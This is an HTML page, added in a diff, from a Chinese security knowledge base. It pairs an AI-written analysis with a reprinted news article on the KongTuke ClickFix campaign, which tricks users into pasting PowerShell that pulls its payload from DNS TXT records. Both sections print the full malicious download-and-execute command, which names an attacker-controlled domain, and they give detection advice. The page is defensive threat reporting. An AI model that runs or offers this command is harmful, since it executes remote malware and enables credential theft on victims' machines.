@@ -1,0 +1,249 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>网络攻击者利用ClickFix脚本中的DNS TXT记录执行恶意PowerShell命令 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>网络攻击者利用ClickFix脚本中的DNS TXT记录执行恶意PowerShell命令</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：网络攻击者利用Click Fix脚本中的DNS TXT记录执行恶意Power Shell命令</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">anquanke</span>
+        发布日期：2026-02-06
+ · 作者：安全客 · <a href="https://www.anquanke.com/post/id/314749" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">安全资讯</span>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">网络攻击</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：主机威胁检测、无文件攻击、LotL攻击、防御规避、恶意进程检测        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【攻击事件背景】
+ClickFix是一类社会工程学攻击手法，与传统窃取账户凭据的钓鱼攻击有本质区别：其通过攻陷正规网站或搭建虚假钓鱼页面，弹出欺骗性的“人机验证”或“Chrome浏览器更新”弹窗，诱骗用户手动执行恶意程序。本文报道的KongTuke是该手法的新变种，自2025年12月底起活跃传播，其显著特征是利用DNS TXT记录存储并获取恶意载荷，标志着该类攻击在规避检测手段上的重要演进。
+
+【时间线】
+- 2025年12月底：KongTuke变种开始活跃传播；
+- 2026年2月6日：文章发布，披露该攻击活动的技术细节；
+- 被攻陷的钓鱼页面承载域名（如emierich.com）因恶意内容仅向特定访问者动态注入，在被检测到之前通常可保持数天活跃状态。
+
+【攻击原理】
+1. 初始接触：用户访问被攻陷的正规网站或虚假钓鱼页面，出现伪造的“人机验证”或“Chrome更新”弹窗；
+2. 剪贴板注入：用户与弹窗交互时，JavaScript脚本自动将恶意PowerShell命令注入用户剪贴板；
+3. 社会工程诱导：弹窗以“修复问题”或“证明非机器人”为幌子，引导用户依次执行 Win+R（打开运行对话框）→ Ctrl+V（粘贴命令）→ 回车（执行）；
+4. 载荷获取：PowerShell通过Resolve-DnsName查询攻击者控制域名（payload.bruemald.top）的TXT记录，获取恶意代码字符串；
+5. 内存执行：iex（Invoke-Expression）将TXT记录内容在内存中立即执行，进而获取第二阶段载荷（通常为信息窃取程序或用于下载其他恶意软件家族的下载器）。
+
+【攻击详情】
+被注入剪贴板的命令结构为：powershell -w h -ep bypass -c &#34;iex((Resolve-DnsName -Type TXT payload.bruemald.top -Server 8.8.8.8).Strings -join&#39;&#39;)&#34;，各参数功能如下：
+- -w h：隐藏PowerShell窗口，避免引起用户警觉；
+- -ep bypass：绕过本地执行策略，允许恶意脚本运行；
+- Resolve-DnsName -Type TXT：本次攻击的核心创新点，从DNS TXT记录而非网页服务器（Invoke-WebRequest/wget/curl）获取恶意载荷；
+- -Server 8.8.8.8：强制通过谷歌公共DNS查询，绕过企业本地DNS过滤机制或域名拦截策略；
+- iex：立即执行从DNS TXT记录获取的文本字符串。
+
+【攻击特征】
+1. 无文件攻击特征：恶意载荷存储于DNS TXT记录中，经iex在内存中直接执行，全程不在磁盘落地、不经过网页服务器下载文件，传统基于文件扫描与URL过滤的检测手段失效；
+2. LotL（Living-off-the-Land）特征：全程滥用系统合法内置工具与基础设施——PowerShell、Windows运行对话框、标准DNS协议及谷歌公共DNS（8.8.8.8），攻击行为与正常系统操作高度融合；
+3. 多层防御规避：隐藏窗口、绕过执行策略、以DNS查询替代HTTP下载以躲避URL过滤器与防火墙扫描、借助公共DNS绕过企业本地DNS安全策略、恶意内容仅向特定访问者动态注入以延长被攻陷域名存活期；
+4. 流量伪装：对企业网络安全监控系统而言，攻击流量表现为向公共DNS解析器（8.8.8.8）发起的标准DNS查询，此类请求在企业网络环境中通常被允许，难以与传统恶意流量区分；
+5. 检测与防御建议：企业应密切监控异常的PowerShell执行链，尤其是同时调用Resolve-DnsName与iex的组合行为（主机侧恶意进程检测）；同时开展用户安全培训，明确告知用户正规验证流程绝不会要求通过Windows运行对话框执行任何命令。
+
+【标签匹配说明】
+- 无文件攻击（核心匹配）：载荷经DNS TXT记录传递并由iex在内存中执行，无文件落地痕迹，属于典型无文件攻击链；
+- LotL攻击（核心匹配）：滥用PowerShell、运行对话框、DNS协议等合法工具与公共基础设施实施攻击；
+- 防御规避（核心匹配）：文章核心主题即该变种的多层检测规避手段（DNS TXT载荷存储、公共DNS绕过本地过滤、选择性动态注入等）；
+- 主机威胁检测、恶意进程检测（次要匹配）：文末给出基于主机侧PowerShell进程执行链监控（Resolve-DnsName+iex组合行为）的检测建议。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T02:31:11</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>网络攻击者利用Click Fix脚本中的DNS TXT记录执行恶意Power Shell命令</p>
+    <div class="analysis" style="white-space:pre-wrap;">“ClickFix” 社会工程学攻击活动迎来全新变种，该变种被命名为
+KongTuke
+。自 2025 年 12 月底起，这一变种被发现处于活跃传播状态，其显著特征是利用
+DNS TXT 记录
+存储并获取恶意载荷，成为该类攻击在规避检测手段上的一次重要转变。
+“ClickFix” 攻击手法的典型操作，是攻陷正规网站或搭建虚假钓鱼页面，在页面中弹出带有欺骗性的 “人机验证” 或 “Chrome 浏览器更新” 弹窗。
+与索要账户凭据的传统钓鱼攻击不同，ClickFix 会诱骗用户
+手动执行恶意程序
+。
+该攻击的实施流程，是引导用户执行一系列特定操作，以 “修复问题” 或 “证明非机器人”：
+按下 Windows 键 + R，打开运行对话框；
+按下 Ctrl+V，将命令粘贴至输入框；
+按下回车键执行命令。
+当用户在网页上与虚假弹窗产生交互时，恶意命令会通过 JavaScript 脚本
+自动注入到用户的剪贴板
+中。
+KongTuke 的 DNS 技术新手段
+在 KongTuke 攻击活动中，剪贴板中的内容为一段 PowerShell 命令，其设计目的是从 DNS 记录中获取恶意代码，而非传统的从网页服务器加载。
+近期的分析结果显示，被注入的命令遵循如下结构：
+plaintext
+powershell -w h -ep bypass -c &#34;iex((Resolve-DnsName -Type TXT payload.bruemald.top -Server 8.8.8.8).Strings -join&#39;&#39;)&#34;
+这段命令包含多项关键执行功能：
+-w h
+：隐藏 PowerShell 窗口，避免引起用户警觉；
+-ep bypass
+：绕过本地执行策略，允许恶意脚本运行；
+Resolve-DnsName
+：这是本次攻击的核心创新点。脚本不再通过 Invoke-WebRequest（wget/curl）从网址下载文件，而是查询受攻击者控制的域名（如 payload.bruemald.top）的 TXT 记录；
+-Server 8.8.8.8
+：强制通过谷歌公共 DNS 进行查询，绕过企业本地 DNS 的过滤机制或域名拦截策略，避免恶意域名在网络层面被阻断；
+iex
+：立即执行（Invoke-Expression）从 DNS TXT 记录中获取的文本字符串。
+而虚假的人机验证弹窗，会引导用户将这段恶意 PowerShell 命令粘贴到 Windows 运行对话框中执行。
+规避检测方式与攻击影响
+攻击者将恶意载荷存储在 DNS TXT 记录中，避免了将恶意文件部署在网页服务器上，从而躲过 URL 过滤器或防火墙的扫描检测。
+对于网络安全监控系统而言，这类操作产生的流量表现为
+向公共 DNS 解析器（8.8.8.8）发起的标准 DNS 查询
+，而这类请求在企业网络环境中通常是被允许的。
+源码分析结果显示了被注入用户剪贴板的恶意 PowerShell 脚本的具体内容，该脚本执行后，会进一步获取第二阶段恶意载荷，这类载荷通常为信息窃取程序，或用于下载其他家族恶意软件的下载器。
+承载这类 ClickFix 钓鱼页面的被攻陷域名（如已发现的
+emierich.com
+），往往能在被检测到前保持数天的活跃状态，原因在于其恶意内容
+仅会向特定访问者进行动态注入
+。
+安全机构建议各企业：密切监控异常的 PowerShell 执行链，尤其是同时调用
+Resolve-DnsName
+和
+iex
+的操作行为；同时开展用户安全培训，明确告知用户 —— 正规的验证流程
+绝不会要求
+通过 Windows 运行对话框执行任何命令。</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：anquanke    </footer>
+</body>
+</html>
